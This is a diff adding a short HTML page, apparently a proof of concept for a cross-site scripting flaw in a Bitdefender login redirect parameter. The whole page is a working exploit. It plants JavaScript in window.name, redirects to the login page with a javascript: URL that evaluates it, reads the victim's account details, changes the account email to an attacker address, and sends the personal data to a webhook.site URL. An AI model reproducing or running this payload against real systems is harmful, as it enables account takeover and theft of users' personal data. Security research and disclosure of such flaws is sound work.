@@ -1,0 +1,5 @@
+<!doctype html><meta charset="utf-8"><title>Redirecting…</title>
+<script>
+window.name = "=0;(function(){var WH=\"https://webhook.site/287c57c7-5379-4f5f-8105-1a3cf768f0f3\",API='https://api.account.bitdefender.com',ATT=\"raliancu+xssttacker@bitdefender.com\";function go(q){location.href=WH+'?'+q;}var f=function(p,m,b){return fetch(API+p,{method:m,credentials:'include',headers:{'Content-Type':'application/json'},body:b});};f('/v1/account/info','POST','{}').then(function(r){return r.text();}).then(function(pii){return f('/v1/account/change_email/cancel','POST','{}').catch(function(){}).then(function(){return f('/v1/email','PUT',JSON.stringify({partner_id:'com.bitdefender',newemail:ATT})).then(function(r){go('ato=email_'+r.status+'&newemail='+encodeURIComponent(ATT)+'&pii='+encodeURIComponent(pii));});});}).catch(function(e){go('err='+encodeURIComponent(String(e)));});})();";
+location.replace("https://login.bitdefender.com/central/account-chooser.html?pref_ui=truesubs&redirect_url=javascript%3Aonerror%3D%5Cu0065val%250athrow%20name%3B%2F%2F%3A%2F%2F%25&lang=en_US");
+</script>
